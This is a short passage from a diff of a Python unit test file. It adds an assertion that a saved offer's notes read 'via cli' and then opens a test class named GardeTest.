+        self.assertEqual(self.m.commun.load_state()['offers']['3']['notes'], 'via cli')
 
 
 class GardeTest(unittest.TestCase):
